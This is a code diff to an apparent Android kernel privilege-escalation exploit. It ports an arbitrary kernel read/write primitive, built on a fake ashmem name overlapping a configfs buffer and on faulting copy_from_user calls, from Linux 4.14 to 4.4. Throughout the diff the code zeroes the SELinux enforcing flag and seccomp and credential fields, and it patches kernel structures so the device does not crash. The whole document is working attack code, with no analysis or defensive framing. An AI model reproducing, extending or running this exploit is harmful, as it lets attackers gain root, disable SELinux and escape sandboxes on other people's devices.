@@ -8,6 +8,7 @@
 #include <cerrno>
 #include <cstring>
 #include <utility>
+#include <vector>
 
 namespace lsprivilege::session {
     struct ExploitSession;
@@ -227,16 +228,27 @@ namespace lsprivilege::route::sigreturn_stack {
 #define ASHMEM_SET_NAME _IOW(__ASHMEMIOC, 1, char[ASHMEM_NAME_LEN])
 #endif
 
-        /* configfs buffer layout reached through the fake ashmem name prefix.
-         * 4.14 kernel ABI: prefix 11 bytes, then struct configfs_buffer. */
+        /* configfs_buffer layout reached through the fake ashmem name prefix.
+         * Both ABIs share prefix 11 bytes and page at 0x10; the mutex state and
+         * binary-write attribute layout differ between 4.4 and 4.14. */
         constexpr size_t kAshmemNamePrefix = 11;
         constexpr size_t kCfgPageOff = 0x10;
+        /* 4.4: struct mutex.count at 0x20, needs_read_fill at 0x48. */
+        constexpr size_t kCfgMutexCountOff = 0x20;
+        constexpr size_t kCfgNeedsReadFillOff = 0x48;
+        /* 4.14: struct mutex.owner at 0x20, wait_lock at 0x28, needs_fill
+         * at 0x40, configfs_bin_buffer at 0x48. */
         constexpr size_t kCfgMutexOwnerOff = 0x20;
         constexpr size_t kCfgMutexWaitLockOff = 0x28;
-        constexpr size_t kCfgNeedsReadFillOff = 0x40;
+        constexpr size_t kCfgNeedsReadFillOff414 = 0x40;
         constexpr size_t kCfgBinBufferOff = 0x48;
         constexpr size_t kCfgBinBufferSizeOff = 0x50;
         constexpr size_t kCfgCbMaxSizeOff = 0x54;
+
+        bool target_is_linux_4_4() {
+            return profile::profile_is_linux_4_4(
+                    session::g_exploit_session.profile.values());
+        }
 
         constexpr int32_t kAcquireCandidates = 64;
         constexpr int32_t kSigreturnAttempts = 8;
@@ -347,8 +359,34 @@ namespace lsprivilege::route::sigreturn_stack {
             return true;
         }
 
-        ssize_t configfs_write_once(int32_t fd, uintptr_t target,
-                                    const void *data, size_t len) {
+        bool set_configfs_buffer_414(int32_t fd, uintptr_t target) {
+            unsigned char blob[128]{};
+            put64(blob, kCfgPageOff - kAshmemNamePrefix, target);
+            put32(blob, kCfgNeedsReadFillOff414 - kAshmemNamePrefix, 0);
+            /* configfs_read_file locks buffer->mutex; zero owner/wait_lock. */
+            for (size_t i = 0; i < 12; i++) {
+                blob[kCfgMutexOwnerOff - kAshmemNamePrefix + i] = 0;
+                blob[kCfgMutexWaitLockOff - kAshmemNamePrefix + i] = 0;
+            }
+            return set_name_blob(fd, blob, sizeof(blob));
+        }
+
+        bool set_configfs_buffer_44(int32_t fd, uintptr_t target) {
+            unsigned char blob[128]{};
+            put64(blob, kCfgPageOff - kAshmemNamePrefix, target);
+            /* 4.4 struct mutex.count == 1 is the unlocked fast-path state. */
+            put32(blob, kCfgMutexCountOff - kAshmemNamePrefix, 1);
+            put32(blob, kCfgNeedsReadFillOff - kAshmemNamePrefix, 0);
+            return set_name_blob(fd, blob, sizeof(blob));
+        }
+
+        bool set_configfs_buffer(int32_t fd, uintptr_t target) {
+            return target_is_linux_4_4() ? set_configfs_buffer_44(fd, target)
+                                         : set_configfs_buffer_414(fd, target);
+        }
+
+        ssize_t configfs_write_once_414(int32_t fd, uintptr_t target,
+                                        const void *data, size_t len) {
             unsigned char blob[128]{};
             put64(blob, kCfgBinBufferOff - kAshmemNamePrefix, target);
             put32(blob, kCfgBinBufferSizeOff - kAshmemNamePrefix,
@@ -360,15 +398,7 @@ namespace lsprivilege::route::sigreturn_stack {
 
         ssize_t configfs_read_once(int32_t fd, uintptr_t target, void *data,
                                    size_t len) {
-            unsigned char blob[128]{};
-            put64(blob, kCfgPageOff - kAshmemNamePrefix, target);
-            put32(blob, kCfgNeedsReadFillOff - kAshmemNamePrefix, 0);
-            /* configfs_read_file locks buffer->mutex; zero owner/wait_lock. */
-            for (size_t i = 0; i < 12; i++) {
-                blob[kCfgMutexOwnerOff - kAshmemNamePrefix + i] = 0;
-                blob[kCfgMutexWaitLockOff - kAshmemNamePrefix + i] = 0;
-            }
-            if (!set_name_blob(fd, blob, sizeof(blob))) return -1;
+            if (!set_configfs_buffer(fd, target)) return -1;
             return pread(fd, data, len, 0);
         }
 
@@ -377,9 +407,113 @@ namespace lsprivilege::route::sigreturn_stack {
                    static_cast<ssize_t>(sizeof(*value));
         }
 
+        /* 4.4 configfs has no binary-write attribute.  Point buffer->page at
+         * the target, then make copy_from_user() partially fault after the
+         * first byte.  fill_write_buffer() copies that byte, zero-pads the
+         * faulted remainder, writes its own NUL at target+2 and returns
+         * -EFAULT, so configfs_write_file() skips flush_write_buffer() (which
+         * would dereference the real ashmem dentry) entirely.  Each call
+         * therefore writes one byte followed by two zero bytes; callers write
+         * ascending and keep two zero-safe bytes after the last field. */
+        bool write_bytes_44(int32_t fd, uintptr_t target, const void *data,
+                            size_t len) {
+            if (len == 0) return true;
+            const long page = sysconf(_SC_PAGESIZE);
+            if (page <= 0) return false;
+            const size_t span = static_cast<size_t>(page) * 2;
+            const auto *const input = static_cast<const unsigned char *>(data);
+            bool all_zero = true;
+            for (size_t i = 0; i < len; i++) {
+                if (input[i] != 0) {
+                    all_zero = false;
+                    break;
+                }
+            }
+            void *const map = mmap(nullptr, span, PROT_READ | PROT_WRITE,
+                                   MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+            if (map == MAP_FAILED) return false;
+            auto *const bytes = static_cast<unsigned char *>(map);
+            if (mprotect(bytes + page, static_cast<size_t>(page), PROT_NONE) != 0) {
+                munmap(map, span);
+                return false;
+            }
+            bool ok = true;
+            if (all_zero) {
+                /* A 2-byte load straddling the PROT_NONE boundary faults
+                 * without copying; copy_from_user's fixup plus
+                 * fill_write_buffer's page[count]=0 zero the whole target
+                 * window.  Sufficient for single zero bytes and zero-filled
+                 * id/securebits/uid ranges. */
+                unsigned char *const source = bytes + page - 1;
+                for (size_t i = 0; i < len; i++) {
+                    if (!set_configfs_buffer_44(fd, target + i)) {
+                        ok = false;
+                        break;
+                    }
+                    errno = 0;
+                    const ssize_t ret = pwrite(fd, source, 2, 0);
+                    if (ret != -1 || errno != EFAULT) {
+                        ok = false;
+                        break;
+                    }
+                }
+            } else {
+                /* arm64 copy_from_user for count=9 copies one aligned 8-byte
+                 * word then faults on byte 8, so the desired eight bytes land
+                 * at target and the two trailing NULs fall at target+8/+9.
+                 * All non-zero channel writes are 8-byte aligned fields; the
+                 * next chunk overwrites the lookahead, and callers leave two
+                 * zero-safe bytes after the final chunk. */
+                if ((len & 7u) != 0) {
+                    munmap(map, span);
+                    return false;
+                }
+                unsigned char *const source = bytes + page - 8;
+                for (size_t off = 0; off < len; off += 8) {
+                    memcpy(source, input + off, 8);
+                    if (!set_configfs_buffer_44(fd, target + off)) {
+                        ok = false;
+                        break;
+                    }
+                    errno = 0;
+                    const ssize_t ret = pwrite(fd, source, 9, 0);
+                    if (ret != -1 || errno != EFAULT) {
+                        ok = false;
+                        break;
+                    }
+                }
+            }
+            munmap(map, span);
+            return ok;
+        }
+
         bool write_bytes(int32_t fd, uintptr_t target, const void *data, size_t len) {
-            return configfs_write_once(fd, target, data, len) ==
-                   static_cast<ssize_t>(len);
+            if (!target_is_linux_4_4()) {
+                return configfs_write_once_414(fd, target, data, len) ==
+                       static_cast<ssize_t>(len);
+            }
+            return write_bytes_44(fd, target, data, len);
+        }
+
+        bool restore_misc_fops(int32_t fd, uintptr_t misc_image, uint64_t real) {
+            if (target_is_linux_4_4()) {
+                unsigned char misc_fix[24]{};
+                if (configfs_read_once(fd, misc_image, misc_fix,
+                                       sizeof(misc_fix)) !=
+                    static_cast<ssize_t>(sizeof(misc_fix))) {
+                    return false;
+                }
+                put64(misc_fix, 0, real);
+                /* misc.fops is followed by misc.list (16 bytes) and then
+                 * parent == NULL; the trailing zero bytes land in parent. */
+                if (!write_bytes(fd, misc_image, misc_fix, sizeof(misc_fix))) {
+                    return false;
+                }
+            } else if (!write_bytes(fd, misc_image, &real, sizeof(real))) {
+                return false;
+            }
+            uint64_t back = 0;
+            return read_u64(fd, misc_image, &back) && back == real;
         }
 
         bool acquire_channel(uintptr_t misc_fops, uintptr_t real_fops) {
@@ -406,10 +540,7 @@ namespace lsprivilege::route::sigreturn_stack {
             (void) write_bytes(fd, state().holder_table.load() +
                                         static_cast<uintptr_t>(kFopsWordLlseek * 8),
                                &noop, sizeof(noop));
-            if (!write_bytes(fd, misc_fops, &real_fops, sizeof(real_fops)))
-                return false;
-            uint64_t back = 0;
-            if (!read_u64(fd, misc_fops, &back) || back != real_fops) return false;
+            if (!restore_misc_fops(fd, misc_fops, real_fops)) return false;
             state().channel_fd = fd;
             pr_success("sigreturn channel fd=%d table=%016zx\n", fd,
                        static_cast<size_t>(state().holder_table.load()));
@@ -479,6 +610,17 @@ namespace lsprivilege::route::sigreturn_stack {
         bool apply_request(int32_t fd, const memory::WriteRequest &request) {
             if (request.mode == memory::WriteMode::Disabled) return false;
             if (request.mode == memory::WriteMode::Zero) {
+                if (target_is_linux_4_4()) {
+                    /* The byte-wise 4.4 path clears a one-byte zero write plus
+                     * its two in-field lookahead bytes: sufficient for the
+                     * SELinux enforcing int and the TIF_SECCOMP/seccomp.mode
+                     * bytes without crossing into thread_info.addr_limit. */
+                    const uint8_t zero = 0;
+                    return write_bytes(fd, request.target, &zero,
+                                       request.preserve_child
+                                               ? sizeof(zero)
+                                               : kernel::SELINUX_ZERO_BYTES);
+                }
                 if (request.preserve_child) {
                     const uint8_t zero = 0;
                     return write_bytes(fd, request.target, &zero, sizeof(zero));
@@ -582,6 +724,7 @@ namespace lsprivilege::route::sigreturn_stack {
             const uint64_t misc_off = layout.ashmem_misc_fops.value_or(0);
             const uint64_t fops_off = layout.ashmem_fops.value_or(0);
             const uint64_t noop_off = layout.noop_llseek_off.value_or(0);
+            const bool abi44 = target_is_linux_4_4();
             if (!misc_off || !fops_off || !noop_off || !state().image_base) {
                 pr_warning("select channel missing layout or image base\n");
                 return false;
@@ -600,6 +743,8 @@ namespace lsprivilege::route::sigreturn_stack {
                 const int32_t start_count = state().candidate_count;
                 int32_t fd = -1;
                 uint64_t got = 0;
+                int32_t n_open = 0, n_read = 0;
+                uint64_t got0 = 0;
                 for (int32_t c = 0; c < kAcquireCandidates; c++) {
                     if (state().candidate_count >=
                         static_cast<int32_t>(state().candidates.size())) {
@@ -607,17 +752,23 @@ namespace lsprivilege::route::sigreturn_stack {
                     }
                     const int32_t candidate = open_ashmem_device();
                     if (candidate < 0) break;
+                    n_open++;
                     state().candidates[static_cast<size_t>(
                             state().candidate_count++)] = candidate;
                     got = 0;
-                    if (read_u64(candidate, misc_image, &got) &&
-                        got == wres.fake_fops) {
+                    const bool rdbg = read_u64(candidate, misc_image, &got);
+                    if (rdbg) n_read++;
+                    if (n_open == 1) got0 = got;
+                    if (rdbg && got == wres.fake_fops) {
                         fd = candidate;
                         break;
                     }
                 }
                 if (fd < 0) {
-                    pr_warning("select channel acquire failed attempt=%d\n", attempt);
+                    pr_warning("select channel acquire failed attempt=%d opens=%d reads=%d got0=%016llx want=%016zx\n",
+                               attempt, n_open, n_read,
+                               static_cast<unsigned long long>(got0),
+                               static_cast<size_t>(wres.fake_fops));
                     for (int32_t i = start_count; i < state().candidate_count; i++) {
                         if (state().candidates[static_cast<size_t>(i)] >= 0) {
                             close(state().candidates[static_cast<size_t>(i)]);
@@ -628,22 +779,25 @@ namespace lsprivilege::route::sigreturn_stack {
                     continue;
                 }
 
-                const uint64_t noop =
-                        static_cast<uint64_t>(image_alias(noop_off));
-                const bool repaired =
-                        write_bytes(fd, wres.fake_fops + 8, &noop, sizeof(noop));
+                /* rb_erase clobbers fake_fops->llseek (offset 0x08).  The 4.4
+                 * byte-wise writer cannot repair it through the active write
+                 * slot (its two-byte lookahead would zero the next pointer
+                 * before the next pwrite resolves f_op->write), and pread/pwrite
+                 * never consult llseek.  4.14's exact binary write repairs it. */
                 const uint64_t real = static_cast<uint64_t>(real_fops);
-                const bool restored =
-                        write_bytes(fd, misc_image, &real, sizeof(real));
-                uint64_t back = 0;
-                const bool misc_ok = restored &&
-                        read_u64(fd, misc_image, &back) && back == real;
+                bool repaired = true;
+                if (!abi44) {
+                    const uint64_t noop = static_cast<uint64_t>(
+                            image_alias(noop_off));
+                    repaired = write_bytes(fd, wres.fake_fops + 8, &noop,
+                                           sizeof(noop));
+                }
+                const bool misc_ok = restore_misc_fops(fd, misc_image, real);
                 if (!repaired) {
                     pr_warning("select channel llseek repair failed errno=%d\n", errno);
                 }
                 if (!misc_ok) {
-                    pr_warning("select channel restore failed misc=%d errno=%d\n",
-                               misc_ok ? 1 : 0, errno);
+                    pr_warning("select channel restore failed errno=%d\n", errno);
                 }
                 state().channel_fd = fd;
                 state().select_fake_fops = wres.fake_fops;
@@ -705,17 +859,47 @@ namespace lsprivilege::route::sigreturn_stack {
                         }
                         if (!restorable) {
                             pr_warning("select helper mmap recovery failed; leaving helper parked\n");
-                        } else if (!write_bytes(fd, state().select_mm_hint,
-                                                &original_mmap,
-                                                sizeof(original_mmap))) {
-                            pr_warning("select helper mmap restore failed errno=%d\n", errno);
                         } else {
-                            state().select_mm_hint = 0;
-                            (void) kill(helper, SIGKILL);
-                            while (waitpid(helper, nullptr, 0) < 0 && errno == EINTR) {
+                            bool restored = false;
+                            if (abi44) {
+                                /* Restore the complete 4.4 mm_struct with mmap
+                                 * patched.  Writing only mmap would leave two
+                                 * zero lookahead bytes in mm_rb; 0x338 covers
+                                 * the object and the trailing zeros land in SLUB
+                                 * padding. */
+                                const size_t mm_bytes =
+                                        kernel::PIXEL2_ABI.mm_struct_bytes;
+                                std::vector<unsigned char> mm_image(mm_bytes, 0);
+                                const ssize_t mm_read = configfs_read_once(
+                                        fd, state().select_mm_hint, mm_image.data(),
+                                        mm_image.size());
+                                if (mm_read !=
+                                    static_cast<ssize_t>(mm_image.size())) {
+                                    pr_warning("select helper mm_struct read failed ret=%zd errno=%d\n",
+                                               mm_read, errno);
+                                } else {
+                                    memcpy(mm_image.data(), &original_mmap,
+                                           sizeof(original_mmap));
+                                    restored = write_bytes(
+                                            fd, state().select_mm_hint,
+                                            mm_image.data(), mm_image.size());
+                                }
+                            } else {
+                                restored = write_bytes(fd, state().select_mm_hint,
+                                                       &original_mmap,
+                                                       sizeof(original_mmap));
                             }
-                            pr_info("select helper restored mmap=%016zx reaped pid=%d\n",
-                                    static_cast<size_t>(original_mmap), helper);
+                            if (!restored) {
+                                pr_warning("select helper mmap restore failed errno=%d\n",
+                                           errno);
+                            } else {
+                                state().select_mm_hint = 0;
+                                (void) kill(helper, SIGKILL);
+                                while (waitpid(helper, nullptr, 0) < 0 && errno == EINTR) {
+                                }
+                                pr_info("select helper restored mmap=%016zx reaped pid=%d\n",
+                                        static_cast<size_t>(original_mmap), helper);
+                            }
                         }
                     }
                     if (state().select_mm_hint == 0) {
